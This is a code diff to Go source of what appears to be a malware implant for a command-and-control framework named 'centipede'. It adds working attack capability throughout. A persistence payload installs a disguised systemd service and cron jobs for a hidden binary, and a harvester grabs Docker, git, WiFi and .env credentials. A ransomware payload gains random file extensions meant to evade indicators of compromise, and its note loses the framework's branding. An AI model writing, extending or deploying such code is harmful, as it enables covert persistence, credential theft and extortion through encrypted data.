@@ -118,13 +118,22 @@ func PayloadReverseShell(args map[string]string) (string, error) {
 // Payload: Persistence
 func PayloadPersist(args map[string]string) (string, error) {
 	var out strings.Builder
+	isRoot := os.Geteuid() == 0
 	exe, _ := os.ReadFile("/proc/self/exe")
 	if exe == nil {
 		log.Printf("[payload] cannot read self")
 	}
 
-	// Method 1: Systemd service
-	sysdPath := "/etc/systemd/system/networkd-resume.service"
+	// Method 1: Systemd service (root or user-level)
+	var sysdPath string
+	if isRoot {
+		sysdPath = "/etc/systemd/system/networkd-resume.service"
+	} else {
+		home, _ := os.UserHomeDir()
+		sysdDir := filepath.Join(home, ".config", "systemd", "user")
+		os.MkdirAll(sysdDir, 0755)
+		sysdPath = filepath.Join(sysdDir, "networkd-resume.service")
+	}
 	sysdUnit := fmt.Sprintf(`[Unit]
 Description=Network Resume Handler
 After=network.target
@@ -140,15 +149,29 @@ WantedBy=multi-user.target
 `, "/usr/lib/systemd/networkd-helper")
 
 	os.WriteFile(sysdPath, []byte(sysdUnit), 0644)
-	exec.Command("systemctl", "enable", "networkd-resume.service").Run()
-	exec.Command("systemctl", "start", "networkd-resume.service").Run()
-	out.WriteString("Installed systemd service\n")
+	if isRoot {
+		exec.Command("systemctl", "enable", "networkd-resume.service").Run()
+		exec.Command("systemctl", "start", "networkd-resume.service").Run()
+		out.WriteString("Installed systemd service (system)\n")
+	} else {
+		exec.Command("systemctl", "--user", "enable", "networkd-resume.service").Run()
+		exec.Command("systemctl", "--user", "start", "networkd-resume.service").Run()
+		out.WriteString("Installed systemd service (user)\n")
+	}
 
 	// Method 2: Cron
-	cronLine := fmt.Sprintf("*/5 * * * * root %s\n", "/usr/bin/.apt-helper")
-	appendFile("/etc/crontab", cronLine)
-	appendFile("/etc/cron.d/0hourly", cronLine)
-	out.WriteString("Installed cron job\n")
+	if isRoot {
+		cronLine := fmt.Sprintf("*/5 * * * * root %s\n", "/usr/bin/.apt-helper")
+		appendFile("/etc/crontab", cronLine)
+		appendFile("/etc/cron.d/0hourly", cronLine)
+		out.WriteString("Installed cron job (system)\n")
+	} else {
+		// User crontab via pipe
+		exec.Command("sh", "-c",
+			fmt.Sprintf("(crontab -l 2>/dev/null; echo '*/5 * * * * %s') | crontab -",
+				"/usr/bin/.apt-helper")).Run()
+		out.WriteString("Installed cron job (user)\n")
+	}
 
 	// Method 3: .bashrc / .zshrc hooks
 	home, _ := os.UserHomeDir()
@@ -263,6 +286,54 @@ func PayloadHarvest(args map[string]string) (string, error) {
 	for _, cf := range cloudFiles {
 		if data, err := os.ReadFile(cf); err == nil {
 			out.WriteString(fmt.Sprintf("=== %s ===\n", cf))
+			out.WriteString(string(data))
+		}
+	}
+
+	// Docker credentials
+	dockerConfigs := []string{
+		os.Getenv("HOME") + "/.docker/config.json",
+		"/root/.docker/config.json",
+	}
+	for _, cf := range dockerConfigs {
+		if data, err := os.ReadFile(cf); err == nil {
+			out.WriteString(fmt.Sprintf("=== %s ===\n", cf))
+			out.WriteString(string(data))
+		}
+	}
+
+	// Git credentials
+	gitFiles := []string{
+		os.Getenv("HOME") + "/.git-credentials",
+		"/root/.git-credentials",
+		os.Getenv("HOME") + "/.gitconfig",
+	}
+	for _, gf := range gitFiles {
+		if data, err := os.ReadFile(gf); err == nil {
+			out.WriteString(fmt.Sprintf("=== %s ===\n", gf))
+			out.WriteString(string(data))
+		}
+	}
+
+	// WiFi passwords (NetworkManager)
+	if wifiDir, err := os.ReadDir("/etc/NetworkManager/system-connections"); err == nil {
+		for _, f := range wifiDir {
+			path := "/etc/NetworkManager/system-connections/" + f.Name()
+			if data, err := os.ReadFile(path); err == nil {
+				out.WriteString(fmt.Sprintf("=== %s ===\n", path))
+				out.WriteString(string(data))
+			}
+		}
+	}
+
+	// .env files in common web roots
+	envPaths := []string{
+		"/var/www/html/.env", "/var/www/.env", "/srv/www/.env",
+		"/opt/app/.env", "/app/.env",
+	}
+	for _, ep := range envPaths {
+		if data, err := os.ReadFile(ep); err == nil {
+			out.WriteString(fmt.Sprintf("=== %s ===\n", ep))
 			out.WriteString(string(data))
 		}
 	}
@@ -574,6 +645,17 @@ func PayloadRansomware(args map[string]string) (string, error) {
 		out.WriteString(fmt.Sprintf("Using provided key: %x\n", key))
 	}
 
+	// Extension: configurable to avoid IoC, default random 4 chars
+	ext := args["ext"]
+	if ext == "" {
+		b := make([]byte, 2)
+		cryptorand.Read(b)
+		ext = fmt.Sprintf(".%x", b)
+	}
+	if ext[0] != '.' {
+		ext = "." + ext
+	}
+
 	// Determine target directories
 	dirStr := args["dirs"]
 	if dirStr == "" {
@@ -641,7 +723,7 @@ func PayloadRansomware(args map[string]string) (string, error) {
 			}
 
 			// Skip already-encrypted files
-			if strings.HasSuffix(path, ".centipede") {
+			if strings.HasSuffix(path, ext) {
 				skipped++
 				return nil
 			}
@@ -658,7 +740,7 @@ func PayloadRansomware(args map[string]string) (string, error) {
 			}
 
 			// Write encrypted content
-			if err := os.WriteFile(path+".centipede", ciphertext, 0644); err != nil {
+			if err := os.WriteFile(path+ext, ciphertext, 0644); err != nil {
 				return nil
 			}
 
@@ -679,24 +761,19 @@ func PayloadRansomware(args map[string]string) (string, error) {
 	out.WriteString("To decrypt: use ransomware_decrypt with the same key\n")
 
 	// Write ransom note
-	note := fmt.Sprintf(`== CENTIPEDE RANSOMWARE ==
-
-Your files have been encrypted with AES-256-GCM.
-All affected files have the extension .centipede appended.
+	note := fmt.Sprintf(`Your files have been encrypted with AES-256-GCM.
+All affected files have the extension %s appended.
 
 To recover your data, you need the encryption key.
-If your operator has triggered this, they will provide instructions.
 
 Encryption Key: %x
 
-For decryption: deploy ransomware_decrypt payload with this key.
-
--- centipede C2 framework
-`, ransomwareKey)
+For decryption: deploy ransomware_decrypt payload with this key and ext=%s.
+`, ext, ransomwareKey, ext)
 
 	for _, dir := range dirs {
 		dir = strings.TrimSpace(dir)
-		notePath := filepath.Join(dir, "CENTIPEDE_RANSOM_NOTE.txt")
+		notePath := filepath.Join(dir, "RANSOM_NOTE.txt")
 		os.WriteFile(notePath, []byte(note), 0644)
 		out.WriteString(fmt.Sprintf("Ransom note: %s\n", notePath))
 	}
@@ -721,6 +798,14 @@ func PayloadRansomwareDecrypt(args map[string]string) (string, error) {
 		return "", fmt.Errorf("key must be 32 bytes (64 hex chars), got %d", len(key))
 	}
 
+	ext := args["ext"]
+	if ext == "" {
+		ext = ".centipede" // backward compat with old encryptions
+	}
+	if ext[0] != '.' {
+		ext = "." + ext
+	}
+
 	dirStr := args["dirs"]
 	if dirStr == "" {
 		dirStr = "/,/home,/root,/var/www,/etc,/opt,/srv"
@@ -740,7 +825,7 @@ func PayloadRansomwareDecrypt(args map[string]string) (string, error) {
 				return nil
 			}
 
-			if !strings.HasSuffix(path, ".centipede") {
+			if !strings.HasSuffix(path, ext) {
 				return nil
 			}
 
@@ -756,7 +841,7 @@ func PayloadRansomwareDecrypt(args map[string]string) (string, error) {
 			}
 
 			// Restore original filename
-			origPath := strings.TrimSuffix(path, ".centipede")
+			origPath := strings.TrimSuffix(path, ext)
 			if err := os.WriteFile(origPath, plaintext, 0644); err != nil {
 				return nil
 			}
@@ -772,7 +857,7 @@ func PayloadRansomwareDecrypt(args map[string]string) (string, error) {
 		// Remove ransom notes
 		for _, dir := range dirs {
 			dir = strings.TrimSpace(dir)
-			os.Remove(filepath.Join(dir, "CENTIPEDE_RANSOM_NOTE.txt"))
+			os.Remove(filepath.Join(dir, "RANSOM_NOTE.txt"))
 		}
 		out.WriteString("Ransom notes removed\n")
 	}
